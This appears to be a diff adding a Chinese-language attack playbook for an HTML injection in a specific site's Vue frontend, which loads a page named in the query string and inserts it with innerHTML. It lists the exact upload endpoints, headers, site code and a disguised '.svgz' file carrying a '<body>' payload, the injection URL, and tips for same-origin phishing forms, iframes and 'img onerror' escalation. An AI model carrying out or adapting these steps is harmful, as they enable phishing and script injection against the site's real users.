@@ -1,0 +1,18 @@
+## 适用判据
+- 前端存在：`location.search.page` → `axios.get('/'+page+'.html')` → `resp.data.split('<body>')[1].split('</body>')[0]` → `el.innerHTML = ...`（Vue v-html）。
+- page 值以 `//` 开头会被当协议相对绝对地址，携带攻击者 host。
+- 载体需满足：HTTPS、返回 `access-control-allow-origin: *`、正文含字面 `<body>...</body>`。
+
+## 载体自举（匿名上传面）
+1) 取游客 token（若有）：`GET /hall/api/gohal/getSysInfo?siteCode=1169...` → token。
+2) 上传：`POST /hall/api/backstage/upload?...&siteCode=1169`，头 `Token/Sitecode:1169/Upload-Business-Id:KYC_HIP`，multipart `uploadfile = 89504e470d0a1a0a + "<body>...payload...</body>"`，文件名 `k.svgz`。
+3) 回读：`GET https://<官方域>/siteadmin/private/kyc/hip/<key>.svgz?Expires=..&OSSAccessKeyId=..&Signature=..&zz=`（V1 签名 host 无关；`&zz=` 吸收前端追加的 `.html`）。
+   - 校验：HTTP 200 / content-length 一致 / `access-control-allow-origin: *` / md5 与上传件一致。
+
+## 注入
+`agreement?page=` + urlencode(`//<官方域>/.../k.svgz?...&zz=`)
+
+## 坑
+- 注入的 `<script>` 经 innerHTML **不执行**；用可渲染标签/表单/iframe 做同源钓鱼，或用 `<img onerror>` 类向量升级（若载体被当 HTML 解析）。
+- 前端 JS 常在独立 CDN 域（如 cdn.raex.vip）；该域不可达时 SPA 不挂载、路由逻辑不执行 → 端到端复现会失败，需用等价 fetch+split+innerHTML 在目标 origin context 验证机制，并在结论中如实标注。
+- 页面若无 CSP，注入标签可渲染；有 CSP 时 frame/form 可能被限制。
